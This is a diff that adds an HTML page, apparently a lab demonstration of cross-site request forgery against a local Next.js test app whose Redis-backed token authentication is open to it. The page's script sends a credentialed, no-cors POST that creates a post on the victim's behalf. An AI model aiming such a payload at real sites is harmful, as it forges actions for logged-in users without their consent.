@@ -1,0 +1,45 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>CSRF demo</title>
+    <style>
+      body {
+        max-width: 36rem;
+        margin: 4rem auto;
+        padding: 0 1rem;
+        font-family: sans-serif;
+        line-height: 1.5;
+      }
+    </style>
+    <script>
+      function submitHandler(event) {
+        event.preventDefault()
+        const formData = new FormData();
+        formData.set('post[title]', "Created by a Fetch CSRF Attack")
+        formData.set('post[body]', "The vulnerable Next.js Route Handler authenticated this request through Redis.")
+        fetch("https://next.app.localhost/token_auth_redis/api/posts", {
+          credentials: "include",
+          method: "POST",
+          mode: "no-cors",
+          body: formData,
+        })
+      }
+    </script>
+  </head>
+  <body>
+    <h1>CSRF demo</h1>
+
+<!--    <form method="post" action="https://next.app.localhost/token_auth_redis/api/posts">-->
+    <form onSubmit="submitHandler(event)">
+      <input type="hidden" name="post[title]" value="Created by a CSRF attack">
+      <input
+        type="hidden"
+        name="post[body]"
+        value="The vulnerable Next.js Route Handler authenticated this request through Redis."
+      >
+      <button type="submit">Create post</button>
+    </form>
+  </body>
+</html>
